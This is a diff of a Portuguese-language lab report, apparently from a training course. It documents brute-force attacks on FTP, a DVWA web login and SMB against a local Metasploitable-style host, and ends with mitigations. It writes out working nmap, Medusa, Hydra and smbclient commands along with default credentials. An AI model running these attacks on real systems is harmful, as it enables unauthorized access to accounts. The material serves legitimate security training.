@@ -31,36 +31,37 @@ ping -c 3 192.168.56.101
 
 ## 🧪 Cenários Estudados
 
-### 1. Serviço FTP
-- **O que é:** *(explique brevemente o que é o protocolo FTP e por que senhas fracas são um risco)*
-O FTP (File Transfer Protocol) é um protocolo de transferência de arquivos que não possui criptografia. O uso de senhas fracas em conjunto com o FTP é uma combinação muito vulnerável à ataques de força bruta e dicionário.
+## Serviço FTP
 
-- **O que foi observado:** *(descreva o que você testou/aprendeu na aula)*
-Para este ataque Primeiro verifiquei portas abertas e as versões dos serviços para 
+**O que é:** O FTP (*File Transfer Protocol*) é um protocolo de transferência de arquivos que não possui criptografia. O uso de senhas fracas em conjunto com o FTP é uma combinação muito vulnerável a ataques de força bruta e dicionário.
 
-- **Evidência:** `![Teste FTP](images/ftp.png)`
+**O que foi observado:** Para este ataque, primeiro verifiquei portas abertas e as versões dos serviços para ver quais estavam vulneráveis. Em seguida, criei wordlists de usuários e senhas. Para o ataque, usei a ferramenta **Medusa** e, após um teste bem-sucedido, encontrei as credenciais (`msfadmin` / `msfadmin`). Depois disso, fiz a conexão FTP, validando assim meu acesso.
 
+**Evidência:**  
+![Teste FTP](images/ftp.png)
 
-Verificar portas abertas e versões dos serviços (`verificando portas abertas.PNG`):
+Verificar portas abertas e versões dos serviços (`verificando portas abertas.PNG`)
 ```bash
 nmap -sV -p 21,22,80,139,445 192.168.56.101
 ```
 
-Criar wordlists para FTP (`Criando wordlists de usuários e senhas.PNG`):
+Criar wordlists para FTP (`Criando wordlists de usuários e senhas.PNG`)
 ```bash
 echo -e "admin\nmsfadmin\nmaria\njoao\nroot" > usuários.txt
 echo -e "123456\npassword\nmsfadmin\nadmin" > senhas.txt
 ```
 
-Ataque de força bruta no FTP com Medusa (`encontrando senhas.PNG`):
+Ataque de força bruta no FTP com Medusa (`encontrando senhas.PNG`)
 ```bash
 medusa -h 192.168.56.101 -U usuários.txt -P senhas.txt -M ftp -t 10
 ```
 
-Conectar via FTP (`conexão ftp.PNG` / `Acesso ftp bem sucedido.PNG`):
+Conectar via FTP (`conexão ftp.PNG` / `Acesso ftp bem sucedido.PNG`)
 ```bash
 ftp 192.168.56.101
 ```
+
+---
 
 ## Formulário Web (DVWA)
 
@@ -71,21 +72,26 @@ ftp 192.168.56.101
 **Evidência:**  
 ![Teste DVWA](images/dvwa.png)
 
-### Wordlists
+Wordlists
 ```bash
 echo -e "admin\nmsfadmin\nmaria\njoao\nroot" > usuários.txt
 echo -e "123456\npassword\nmsfadmin\nadmin" > senhas.txt
 ```
 
-### Automação de tentativas de login em formulário web (DVWA) com Hydra
+Automação de tentativas de login em formulário web (DVWA) com Hydra
 ```bash
 hydra -L usuários.txt -P senhas.txt 192.168.56.101 http-post-form "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:Login failed"
 ```
 
-### 3. Serviço SMB
-- **O que é:** *(explique brevemente o que é o SMB e o conceito de password spraying)*
-- **O que foi observado:** *(descreva o que você testou/aprendeu)*
-- **Evidência:** `![Teste SMB](images/smb.png)`
+---
+
+## Serviço SMB
+
+**O que é:** O SMB (*Server Message Block*) é um protocolo de compartilhamento de arquivos através da rede; com ele é possível acessar arquivos, pastas, impressoras, etc. O SMB deve ser usado exclusivamente em redes internas, do contrário pode se tornar um alvo constante de ataques de *password spraying*, também conhecido como pulverização de senhas. Neste ataque, o invasor testa uma única senha para múltiplos usuários, tornando assim o ataque quase imperceptível.
+
+**O que foi observado:** Para este ataque, fiz uma enumeração de usuários e criei um arquivo para salvar a saída com a lista de usuários encontrados. Em seguida, visualizei o arquivo com os nomes de usuários e criei uma wordlist com alguns nomes descobertos na enumeração e outra wordlist com senhas publicamente conhecidas como fracas e padrão. Usei o **Medusa** como ferramenta para o ataque e obtive um resultado bem-sucedido, encontrando a combinação (`msfadmin` / `msfadmin`). Por último, validei o meu acesso.
+
+**Evidência:**
 
 Enumerar usuários e salvar saída (`enumeração de usuários.PNG`):
 ```bash
@@ -116,10 +122,12 @@ smbclient -L //192.168.56.101 -U msfadmin
 ---
 
 ## 🛡️ Medidas de Mitigação e Prevenção
-- Uso de senhas fortes e políticas de complexidade.
+- Aplicar políticas de senhas fortes.
 - Limitação de tentativas de login (*rate limiting*) e bloqueio temporário de conta.
 - Autenticação multifator (MFA).
 - Desativar serviços ou portas que não estejam em uso.
+- Restrinja permissões de usuários e limite o acesso por IP.
+- Desative o FTP comum e migre para SFTP (que roda sobre SSH) ou FTPS (FTP com criptografia TLS/SSL).
 
 ---
 
